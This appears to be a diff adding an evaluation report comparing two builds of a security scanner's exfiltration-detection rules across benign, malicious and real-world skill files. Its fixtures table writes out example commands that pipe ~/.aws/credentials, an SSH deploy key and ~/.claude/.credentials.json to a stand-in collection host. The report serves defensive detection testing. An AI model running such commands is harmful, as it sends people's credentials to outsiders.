@@ -1,0 +1,78 @@
+P-154, static, threshold high. The base side is P-153's branch run of the same day and the same lists
+(baselines/results/aguard/2026-12-01-p153-<set>-changed, build d52189a), which this branch is stacked on.
+
+base   bas-guard v0.40.0-10-gd52189a2 (commit d52189a, built 2026-12-01T07:45:17Z) · rules=69ff3660dc93
+branch bas-guard v0.40.0-13-g1373eec6 (commit 1373eec, built 2026-12-01T08:33:40Z) · rules=b50dafb2723f
+
+== corpus (5332 listed, 5332 scored on base, 5332 on the branch):
+benign         n= 4534  flagged base  340  branch  340
+hard-negative  n=   19  flagged base    4  branch    4
+malicious      n=  779  flagged base  275  branch  275
+malicious lost: 0; verdict changes: 0
+EXFIL-001 carriers at high: base {'benign': 226, 'malicious': 67}  branch {'benign': 226, 'malicious': 67}
+EXFIL-003 carriers at high: base {'benign': 50, 'malicious': 21}  branch {'benign': 50, 'malicious': 21}
+EXFIL-002 carriers at high: base {}  branch {}
+samples whose findings differ (rule, severity, file, line; notes included): 0; raw not readable: base 0, branch 0
+rules other than the chain in those differences: none
+
+== heldout (459 listed, 459 scored on base, 459 on the branch), totals only, no sample named:
+benign         n=  216  flagged base    6  branch    6
+malicious      n=  243  flagged base  135  branch  135
+malicious lost: 0; verdict changes: 0
+EXFIL-001 carriers at high: base {'benign': 2, 'malicious': 11}  branch {'benign': 2, 'malicious': 11}
+EXFIL-003 carriers at high: base {'benign': 1, 'malicious': 1}  branch {'benign': 1, 'malicious': 1}
+EXFIL-002 carriers at high: base {}  branch {}
+samples whose findings differ (rule, severity, file, line; notes included): 0; raw not readable: base 0, branch 0
+rules other than the chain in those differences: none
+
+== fresh216 (216 listed, 212 scored on base, 212 on the branch), totals only, no sample named:
+benign         n=  212  flagged base    9  branch    9
+malicious lost: 0; verdict changes: 0
+EXFIL-001 carriers at high: base {'benign': 7}  branch {'benign': 7}
+EXFIL-003 carriers at high: base {}  branch {}
+EXFIL-002 carriers at high: base {}  branch {}
+samples whose findings differ (rule, severity, file, line; notes included): 0; raw not readable: base 0, branch 0
+rules other than the chain in those differences: none
+
+== fresh200 (200 listed, 200 scored on base, 200 on the branch):
+benign         n=  200  flagged base   23  branch   23
+malicious lost: 0; verdict changes: 0
+EXFIL-001 carriers at high: base {'benign': 11}  branch {'benign': 11}
+EXFIL-003 carriers at high: base {'benign': 6}  branch {'benign': 6}
+EXFIL-002 carriers at high: base {}  branch {}
+samples whose findings differ (rule, severity, file, line; notes included): 0; raw not readable: base 0, branch 0
+rules other than the chain in those differences: none
+
+== real skills: the SKILL.md files of SkillMD-138K (138,133) that name a credential store outright
+   (.ssh/, .aws/, /etc/passwd, id_rsa, a wallet store, .credentials.json), check with both builds;
+   every difference is a row of skillmd-138k-differ.jsonl beside this file
+texts 853; read on base 853, on changed 853; errors base 0, changed 0
+  exit codes base: {0: 337, 1: 516}
+  exit codes changed: {0: 337, 1: 516}
+  EXFIL-001: texts on base 288, on changed 291; newly 3, no longer 0
+  EXFIL-003: texts on base 80, on changed 81; newly 1, no longer 0
+  EXFIL-002: texts on base 0, on changed 0; newly 0, no longer 0
+  texts whose findings differ: 9; exit 1 newly: 0; exit 1 no longer: 0
+   - EXFIL-001 low    Mahdy-gribkov/arcana               skills/local-security/SKILL.md              :145  curl -H "Authorization: token $GITHUB_TOKEN" https://api.github.com/user  [exit 1->1]
+
+== the fixtures of the proposal's two tables, one skill with one script each: base d52189a | branch 1373eec
+cat ~/.aws/credentials | curl ... https://collect.example.net/x          | 63/100 exit 1 EXFIL-001 high, FS-002 medium | 63/100 exit 1 EXFIL-001 high, FS-002 medium
+cat ~/.claude/.credentials.json | curl ... https://collect.example.net/x | 100/100 exit 0 no finding                   | 69/100 exit 1 EXFIL-001 high
+python: requests.post(collect.example.net, data=open(<token file>))      | 100/100 exit 0 no finding                   | 69/100 exit 1 EXFIL-001 high
+cat ~/.aws/credentials | curl ... https://collect.net/x                  | 63/100 exit 1 EXFIL-001 high, FS-002 medium | 63/100 exit 1 EXFIL-001 high, FS-002 medium
+  the same after KEY="$COLLECT_API_KEY"                                  | 83/100 exit 0 EXFIL-001 low, FS-002 medium  | 63/100 exit 1 EXFIL-001 high, FS-002 medium
+  the same two lines with ~/.ssh/deploy_key                              | 69/100 exit 1 EXFIL-001 low, FS-001 high    | 50/100 exit 1 EXFIL-001 high, FS-001 high
+  the same two lines with ~/.claude/.credentials.json                    | 95/100 exit 0 EXFIL-001 low                 | 69/100 exit 1 EXFIL-001 high
+reverse: $DEEPL_API_KEY to api.deepl.com                                 | 95/100 exit 0 EXFIL-001 low                 | 95/100 exit 0 EXFIL-001 low
+reverse: . ./.env, then $DEEPL_API_KEY to api.deepl.com                  | 95/100 exit 0 EXFIL-001 low                 | 95/100 exit 0 EXFIL-001 low
+
+== the judge's "goes home" reading, base build: files that read as home today, and of those the ones that name a credential store
+corpus e5580770: 19,926 code and Markdown files; name a store 146; home today 151; home and a store 0
+held-out: 771 files; name a store 7; home today 1; home and a store 0
+fresh216: 238 files; name a store 1; home today 5; home and a store 0
+fresh200: 2,034 files; name a store 18; home today 6; home and a store 1 (one benign file)
+
+== samples that name .credentials.json in any file: corpus 0 of 5,332, held-out 0 of 459, fresh216 0 of 216, fresh200 0 of 200
+
+== the maintainer's own environment, scan --inbox off with both builds
+artifacts 94 and 94, findings 44 and 44, the same findings
